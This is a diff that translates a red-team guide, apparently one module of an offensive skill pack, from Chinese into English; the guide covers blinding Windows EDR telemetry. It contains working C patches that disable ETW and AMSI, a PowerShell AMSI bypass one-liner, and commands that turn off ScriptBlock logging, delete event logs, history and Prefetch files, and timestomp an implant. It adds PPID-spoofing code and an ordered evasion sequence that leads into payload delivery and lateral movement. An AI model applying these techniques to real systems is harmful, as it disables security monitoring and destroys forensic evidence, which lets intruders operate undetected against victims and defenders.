@@ -1,38 +1,38 @@
-# 遥测致盲：ETW / AMSI / 反取证
+# Telemetry Blinding: ETW / AMSI / Anti-Forensics
 
-> 仅限授权红队 / 对抗演练 / 自有产品测试，禁止用于未授权目标。
+> Authorized red team / adversary emulation / testing of your own products only; prohibited against unauthorized targets.
 
-EDR 的检测能力很大程度依赖 ETW（Event Tracing for Windows）与 AMSI（Antimalware Scan Interface）这两条遥测管道。
-本文档汇总针对这两条管道的红队对策，并补充 Sysmon / PowerShell logging / 时间戳 spoof 等反取证组合。
+An EDR's detection capability depends heavily on two telemetry pipelines: ETW (Event Tracing for Windows) and AMSI (Antimalware Scan Interface).
+This document summarizes red-team countermeasures against these two pipelines, and adds anti-forensics combinations such as Sysmon / PowerShell logging / timestamp spoofing.
 
-对照 MITRE ATT&CK：T1562.001 / T1562.002 / T1562.006 / T1070 / T1027。
+MITRE ATT&CK mapping: T1562.001 / T1562.002 / T1562.006 / T1070 / T1027.
 
-## 1. ETW 内部结构
+## 1. ETW Internal Structure
 
-ETW 是 Windows 内置的高性能事件追踪框架，EDR 用它做"轻量内核遥测"。
-红队最关心的 provider：
+ETW is Windows' built-in high-performance event tracing framework; EDRs use it for "lightweight kernel telemetry".
+Providers of most concern to red teams:
 
-| Provider GUID | 名称 | 谁在用 |
+| Provider GUID | Name | Used by |
 |--------------|------|--------|
-| `{F4E1897C-BB5D-5668-F1D8-040F4D8DD344}` | Microsoft-Windows-Threat-Intelligence (ETW-TI) | Defender、MDE、第三方 EDR |
-| `{A0C1853B-5C40-4B15-8766-3CF1C58F985A}` | Microsoft-Antimalware-Scan-Interface | Defender AMSI 上报 |
-| `{22FB2CD6-0E7B-422B-A0C7-2FAD1FD0E716}` | Microsoft-Windows-Kernel-Process | 进程 / 线程基础事件 |
-| `{2839FF94-8F12-4E1B-82E3-AF7AF77A450F}` | Microsoft-Windows-DotNETRuntime | .NET 加载、JIT |
-| `{E13C0D23-CCBC-4E12-931B-D9CC2EEE27E4}` | .NET CLR | CLR 启动 |
+| `{F4E1897C-BB5D-5668-F1D8-040F4D8DD344}` | Microsoft-Windows-Threat-Intelligence (ETW-TI) | Defender, MDE, third-party EDRs |
+| `{A0C1853B-5C40-4B15-8766-3CF1C58F985A}` | Microsoft-Antimalware-Scan-Interface | Defender AMSI reporting |
+| `{22FB2CD6-0E7B-422B-A0C7-2FAD1FD0E716}` | Microsoft-Windows-Kernel-Process | Basic process / thread events |
+| `{2839FF94-8F12-4E1B-82E3-AF7AF77A450F}` | Microsoft-Windows-DotNETRuntime | .NET loading, JIT |
+| `{E13C0D23-CCBC-4E12-931B-D9CC2EEE27E4}` | .NET CLR | CLR startup |
 
-### 关键用户态 API
+### Key User-Mode APIs
 
-| API | DLL | 作用 |
+| API | DLL | Purpose |
 |-----|-----|------|
-| `EtwEventWrite` | `ntdll.dll` | 写事件（最常用） |
-| `EtwEventWriteFull` | `ntdll.dll` | 带 activity ID 的事件 |
-| `EtwEventWriteEx` | `ntdll.dll` | 扩展版本 |
-| `NtTraceEvent` | `ntdll.dll` | EtwEventWrite 底层 |
-| `NtTraceControl` | `ntdll.dll` | 控制 trace session（启/停/查询 provider） |
-| `EtwEventEnabled` | `ntdll.dll` | provider 是否启用 |
-| `EtwEventRegister` | `ntdll.dll` | 注册 provider |
+| `EtwEventWrite` | `ntdll.dll` | Writes events (most commonly used) |
+| `EtwEventWriteFull` | `ntdll.dll` | Events with an activity ID |
+| `EtwEventWriteEx` | `ntdll.dll` | Extended version |
+| `NtTraceEvent` | `ntdll.dll` | Underlying implementation of EtwEventWrite |
+| `NtTraceControl` | `ntdll.dll` | Controls trace sessions (start/stop/query providers) |
+| `EtwEventEnabled` | `ntdll.dll` | Whether the provider is enabled |
+| `EtwEventRegister` | `ntdll.dll` | Registers a provider |
 
-### 调用链
+### Call Chain
 
 ```text
 应用代码 EventWrite(...)
@@ -43,11 +43,11 @@ ETW 是 Windows 内置的高性能事件追踪框架，EDR 用它做"轻量内�
   → 内核 ETW core → 消费端（EDR 用户态进程订阅 session）
 ```
 
-## 2. ETW Patch 三种方法
+## 2. Three ETW Patching Methods
 
-### 方法 A：EtwEventWrite head patch
+### Method A: EtwEventWrite Head Patch
 
-直接把 `ntdll!EtwEventWrite` 入口改成立即返回成功：
+Modify the entry point of `ntdll!EtwEventWrite` directly so that it immediately returns success:
 
 ```text
 原始：
@@ -60,7 +60,7 @@ patch 后（x64）：
   C3                       ret
 ```
 
-C 代码：
+C code:
 
 ```c
 #include <windows.h>
@@ -86,23 +86,23 @@ BOOL PatchEtwEventWrite(void) {
 }
 ```
 
-**OPSEC 警告**：写 ntdll 内存本身是 ETW-TI 监控的 `ALPC_MODIFY_PROCESS` / `PROTECTVM` 事件源。
-必须 **先用 indirect syscall + 绕过 NtProtectVirtualMemory hook 后再 patch**，
-否则 patch 还没生效 EDR 就已经收到告警。
+**OPSEC warning**: Writing to ntdll memory itself is a source of `ALPC_MODIFY_PROCESS` / `PROTECTVM` events monitored by ETW-TI.
+You must **first use an indirect syscall + bypass the NtProtectVirtualMemory hook, and only then patch**; 
+otherwise the EDR will already have received an alert before the patch takes effect.
 
-### 方法 B：EtwEventEnabled always-false
+### Method B: EtwEventEnabled Always-False
 
-更隐蔽：不修改 `EtwEventWrite`，而是让 `EtwEventEnabled` 永远返回 FALSE，
-应用层会自己判断 "provider 没开" → 不调用 `EtwEventWrite`，对内存 hash 完整性检查更友好（很多 EDR 校验 `EtwEventWrite` 字节）。
+More stealthy: do not modify `EtwEventWrite`; instead make `EtwEventEnabled` always return FALSE.
+The application itself then decides "the provider is not enabled" -> does not call `EtwEventWrite`, which is friendlier to memory hash integrity checks (many EDRs verify the `EtwEventWrite` bytes).
 
 ```c
 // EtwEventEnabled 通常返回 BOOLEAN (1 byte)
 BYTE patch[] = { 0x32, 0xC0, 0xC3 };   // xor al,al; ret
 ```
 
-### 方法 C：NtTraceControl 关 provider
+### Method C: NtTraceControl to Turn Off the Provider
 
-用 syscall 直接关闭 EDR session（侵入式，但是不动 ntdll 字节）：
+Use a syscall to directly close the EDR session (intrusive, but does not modify ntdll bytes):
 
 ```c
 // NtTraceControl(EtwpStopTrace, ...)
@@ -110,12 +110,12 @@ BYTE patch[] = { 0x32, 0xC0, 0xC3 };   // xor al,al; ret
 // 适用于 Local Admin + UAC bypass 后
 ```
 
-实战中较少用，因为：
+In practice this is rarely used, because:
 
-- 关 session 本身会触发"ETW provider stopped"事件被另一条管道感知
-- 需要高权限
+- Closing the session itself triggers an "ETW provider stopped" event that is sensed through another pipeline
+- It requires high privileges
 
-### 方法 D：内核态 ETW patch（仅在已有 BYOVD/内核读写时）
+### Method D: Kernel-Mode ETW Patch (only when BYOVD/kernel read-write access is already available)
 
 ```text
 nt!EtwpEventTracingProviderEnableInfo
@@ -123,14 +123,14 @@ nt!EtwThreatIntProvRegHandle
 直接置 0 让所有 ETW-TI 事件被丢弃
 ```
 
-属于 attack-chain 的 BYOVD 阶段，本 skill 不深入。
+This belongs to the BYOVD stage of attack-chain and is not covered in depth in this skill.
 
 ## 3. AMSI Bypass
 
-AMSI 是 Windows 提供给 PowerShell / .NET / WMI / VBA 在执行脚本前做反病毒扫描的接口。
-红队最常碰到的是 PowerShell + AMSI。
+AMSI is the interface Windows provides to PowerShell / .NET / WMI / VBA for antivirus scanning before scripts are executed.
+Red teams most often encounter PowerShell + AMSI.
 
-### 经典 AmsiScanBuffer Patch
+### Classic AmsiScanBuffer Patch
 
 ```c
 // amsi.dll!AmsiScanBuffer 入口写：
@@ -155,41 +155,41 @@ BOOL PatchAmsi(void) {
 }
 ```
 
-PowerShell 一句话版本（仅参考检测对抗，本身被签名 / Defender 拦截）：
+PowerShell one-liner version (for detection-countermeasure reference only; itself signatured / blocked by Defender):
 
 ```powershell
 # 概念演示——真实环境必须配合混淆 / HWBP
 [Ref].Assembly.GetType('System.Management.Automation.'+$([char]65+'msi'+'Utils')).GetField($([char]97+'msiInitFailed'),'NonPublic,Static').SetValue($null,$true)
 ```
 
-### 进阶方案 1：Hardware Breakpoint AMSI Bypass
+### Advanced Approach 1: Hardware Breakpoint AMSI Bypass
 
-不动 amsi.dll 内存（不会触发完整性扫描）：
+Do not modify amsi.dll memory (does not trigger integrity scans):
 
 1. AddVectoredExceptionHandler
-2. 在 `AmsiScanBuffer` 入口设 `DR0`
-3. VEH 命中时设置 `RAX = 0x80070057`、`RIP = ret 指令地址`、`RSP += 8`
+2. Set `DR0` at the `AmsiScanBuffer` entry point
+3. When the VEH fires, set `RAX = 0x80070057`, `RIP = address of the ret instruction`, `RSP += 8`
 4. ContinueExecution
 
-与 unhook-techniques.md 的 HWBP Blindside 同一套基础设施，可以共用 VEH。
+Shares the same infrastructure as the HWBP Blindside in unhook-techniques.md; the VEH can be reused.
 
-### 进阶方案 2：AmsiContext / AmsiSession 损坏
+### Advanced Approach 2: Corrupt AmsiContext / AmsiSession
 
-构造畸形 `AmsiContext` 结构，让 `AmsiScanBuffer` 内部因为校验失败提前返回 success：
+Construct a malformed `AmsiContext` structure so that `AmsiScanBuffer` fails its internal validation and returns success early:
 
 ```text
 // AmsiContext 头部应该是 "AMSI" 魔数
 // 改成 "XXXX" → AmsiScanBuffer 内部校验失败但返回 S_OK + AMSI_RESULT_CLEAN
 ```
 
-### 进阶方案 3：Reflective 加载副本 amsi.dll
+### Advanced Approach 3: Reflectively Load a Copy of amsi.dll
 
-不用系统 amsi.dll，把一份干净副本反射加载到自己进程，并重定向 PowerShell 引擎对 AMSI 的调用。
-适用于已经在加载阶段拦截 PowerShell.exe 启动的高级 EDR。
+Do not use the system amsi.dll; reflectively load a clean copy into your own process and redirect the PowerShell engine's calls to AMSI.
+Suitable for advanced EDRs that already intercept PowerShell.exe startup at load time.
 
-## 4. 反取证：清除痕迹
+## 4. Anti-Forensics: Erasing Traces
 
-### PowerShell ScriptBlock Logging 关闭
+### Disabling PowerShell ScriptBlock Logging
 
 ```powershell
 # 注册表（需管理员）
@@ -207,7 +207,7 @@ Set-ItemProperty -Path 'HKLM:\SOFTWARE\Policies\Microsoft\Windows\PowerShell\Tra
 #   Windows PowerShell → Turn on PowerShell Script Block Logging = Disabled
 ```
 
-### 清 PowerShell history
+### Clearing PowerShell History
 
 ```powershell
 # 当前会话
@@ -216,7 +216,7 @@ Clear-History
 Remove-Item (Get-PSReadLineOption).HistorySavePath -Force -ErrorAction SilentlyContinue
 ```
 
-### 清 Prefetch
+### Clearing Prefetch
 
 ```powershell
 # 需要 SYSTEM
@@ -225,7 +225,7 @@ Remove-Item 'C:\Windows\Prefetch\implant*.pf' -Force
 # Remove-Item 'C:\Windows\Prefetch\*.pf' -Force
 ```
 
-### 清 ETL log
+### Clearing ETL Logs
 
 ```powershell
 # 停 session 后删 etl
@@ -235,7 +235,7 @@ Remove-Item 'C:\Windows\System32\winevt\Logs\Security.evtx' -Force -ErrorAction 
 # 更隐蔽：内存中 patch wevtsvc.dll 的 EventLog API（属于 T1070.001）
 ```
 
-### 时间戳 spoof (T1070.006)
+### Timestamp Spoofing (T1070.006)
 
 ```powershell
 $f = 'C:\Windows\Temp\implant.dll'
@@ -245,26 +245,26 @@ $ref = 'C:\Windows\System32\notepad.exe'
 (Get-Item $f).LastAccessTime = (Get-Item $ref).LastAccessTime
 ```
 
-## 5. Sysmon 监控规避
+## 5. Sysmon Monitoring Evasion
 
-Sysmon 是社区最常见的免费遥测（很多企业用 olaf 配置）。
-关键事件：
+Sysmon is the most common free telemetry tool in the community (many enterprises use the olaf configuration).
+Key events:
 
-| Event ID | 含义 |
+| Event ID | Meaning |
 |----------|------|
-| 1 | ProcessCreate（含 PPID、CommandLine、Hash） |
-| 7 | ImageLoad（DLL 加载） |
+| 1 | ProcessCreate (including PPID, CommandLine, Hash) |
+| 7 | ImageLoad (DLL loading) |
 | 8 | CreateRemoteThread |
-| 10 | ProcessAccess（OpenProcess） |
+| 10 | ProcessAccess (OpenProcess) |
 | 11 | FileCreate |
-| 12/13/14 | 注册表 |
+| 12/13/14 | Registry |
 | 22 | DNS Query |
-| 25 | ProcessTampering（image hollowing） |
+| 25 | ProcessTampering (image hollowing) |
 
-### 规避思路
+### Evasion Ideas
 
-1. **不创建新进程** — 全部在已注入进程内行动，避开 Event ID 1
-2. **PPID Spoof** — 用 `UpdateProcThreadAttribute(PROC_THREAD_ATTRIBUTE_PARENT_PROCESS)` 把 PPID 设为 `explorer.exe`，让 Sysmon ProcessCreate 看着合法
+1. **Do not create new processes** - operate entirely inside an already-injected process, avoiding Event ID 1
+2. **PPID Spoofing** - use `UpdateProcThreadAttribute(PROC_THREAD_ATTRIBUTE_PARENT_PROCESS)` to set the PPID to `explorer.exe`, so that Sysmon ProcessCreate looks legitimate
 
 ```c
 STARTUPINFOEX si = {0};
@@ -283,26 +283,26 @@ CreateProcessW(L"C:\\Windows\\System32\\notepad.exe", NULL, NULL, NULL, FALSE,
     EXTENDED_STARTUPINFO_PRESENT, NULL, NULL, &si.StartupInfo, &pi);
 ```
 
-3. **Unbacked memory + 不动镜像** — Process Hollowing 在新版 Sysmon 已经被 Event ID 25 捕获。
-   首选用 **module stomping**（覆盖已加载合法 DLL 的某节区）或 **dirty vanity** 等较新技术，
-   配合 PPID spoof
-4. **不要远程线程** — 避免 Event ID 8；用 `NtCreateThreadEx` 在自己进程内执行 / APC / Early Bird APC
-5. **DNS 走 DoH / HTTPS** — 避免 Event ID 22
+3. **Unbacked memory + do not touch the image** - newer Sysmon versions already capture Process Hollowing via Event ID 25.
+   Prefer newer techniques such as **module stomping** (overwriting a section of an already-loaded legitimate DLL) or **dirty vanity**,
+   combined with PPID spoofing
+4. **No remote threads** - avoid Event ID 8; use `NtCreateThreadEx` within your own process for execution / APC / Early Bird APC
+5. **DNS over DoH / HTTPS** - avoid Event ID 22
 
-## 6. Call Stack Spoof + 时间戳让事件像合法软件
+## 6. Call Stack Spoofing + Timestamps to Make Events Look Like Legitimate Software
 
-即使 ProcessCreate 没办法不触发（比如某些场景必须 spawn child），可以：
+Even when ProcessCreate cannot be avoided (for example, some scenarios require spawning a child), you can:
 
-- 把 CommandLine 改成与某个合法软件相似的格式
-- PPID spoof 到 services.exe（伪装 SCM 启动的服务）
-- 修改 ImageLoad 看到的 Image hash：通过 module stomping 把 implant 代码放进一个签名 DLL 内存空间
-- 配合 CallStackSpoofer：Sysmon 即使开了 EnableCallTracing 也看不到 implant 帧
+- Change the CommandLine to a format resembling that of legitimate software
+- Spoof the PPID to services.exe (disguised as a service started by SCM)
+- Modify the Image hash seen by ImageLoad: place implant code into the memory space of a signed DLL via module stomping
+- Combine with CallStackSpoofer: even with EnableCallTracing enabled, Sysmon cannot see implant frames
 
-## 7. 实战 OPSEC：操作顺序
+## 7. Practical OPSEC: Order of Operations
 
-**顺序错了 EDR 会先收到告警**，导致后续动作直接被熔断。
+**If the order is wrong, the EDR receives an alert first**, causing subsequent actions to be cut off directly.
 
-正确顺序：
+Correct order:
 
 ```text
 1. AMSI bypass (HWBP 优先，避免写 amsi.dll)
@@ -319,7 +319,7 @@ CreateProcessW(L"C:\\Windows\\System32\\notepad.exe", NULL, NULL, NULL, FALSE,
 7. 清痕迹 (PowerShell history / Prefetch / 时间戳)
 ```
 
-错误顺序示例：
+Example of the wrong order:
 
 ```text
 ❌ 先 unhook ntdll → ETW-TI 立即上报 PROTECTVM + module modification → SOC 已经收到告警
@@ -327,20 +327,20 @@ CreateProcessW(L"C:\\Windows\\System32\\notepad.exe", NULL, NULL, NULL, FALSE,
 ✅ AMSI → ETW → unhook → spoof → payload
 ```
 
-## 参考资料
+## References
 
-- ETW Threat Intelligence Provider：<https://learn.microsoft.com/en-us/windows/win32/etw/event-tracing-portal>
-- ETW Patching 综述：<https://www.mdsec.co.uk/2020/03/hiding-your-net-etw/>
-- AMSI Bypass 大全：<https://github.com/S3cur3Th1sSh1t/Amsi-Bypass-Powershell>
-- Sysmon olaf 配置：<https://github.com/olafhartong/sysmon-modular>
-- PPID Spoofing：<https://blog.didierstevens.com/2017/03/20/>
-- Ekko sleep mask：<https://github.com/Cracked5pider/Ekko>
-- Foliage sleep obfuscation：<https://github.com/SecIdiot/FOLIAGE>
-- MITRE T1562.002 (Disable Windows Event Logging)：<https://attack.mitre.org/techniques/T1562/002/>
-- MITRE T1562.006 (Indicator Blocking)：<https://attack.mitre.org/techniques/T1562/006/>
-- MITRE T1070 (Indicator Removal)：<https://attack.mitre.org/techniques/T1070/>
+- ETW Threat Intelligence Provider: <https://learn.microsoft.com/en-us/windows/win32/etw/event-tracing-portal>
+- ETW Patching overview: <https://www.mdsec.co.uk/2020/03/hiding-your-net-etw/>
+- AMSI Bypass collection: <https://github.com/S3cur3Th1sSh1t/Amsi-Bypass-Powershell>
+- Sysmon olaf configuration: <https://github.com/olafhartong/sysmon-modular>
+- PPID Spoofing: <https://blog.didierstevens.com/2017/03/20/>
+- Ekko sleep mask: <https://github.com/Cracked5pider/Ekko>
+- Foliage sleep obfuscation: <https://github.com/SecIdiot/FOLIAGE>
+- MITRE T1562.002 (Disable Windows Event Logging): <https://attack.mitre.org/techniques/T1562/002/>
+- MITRE T1562.006 (Indicator Blocking): <https://attack.mitre.org/techniques/T1562/006/>
+- MITRE T1070 (Indicator Removal): <https://attack.mitre.org/techniques/T1070/>
 
-## 路由回调
+## Routing Callback
 
-完成本三件套（hook 调研 → unhook → telemetry 致盲）后，回到 `SKILL.md` Step 5 在 sandbox 验证，
-然后按 `attack-chain/` 的 initial access 与 lateral movement 章节进入下一阶段。
+After completing this trio (hook survey -> unhook -> telemetry blinding), return to `SKILL.md` Step 5 to validate in the sandbox,
+then proceed to the next stage following the initial access and lateral movement chapters in `attack-chain/`.
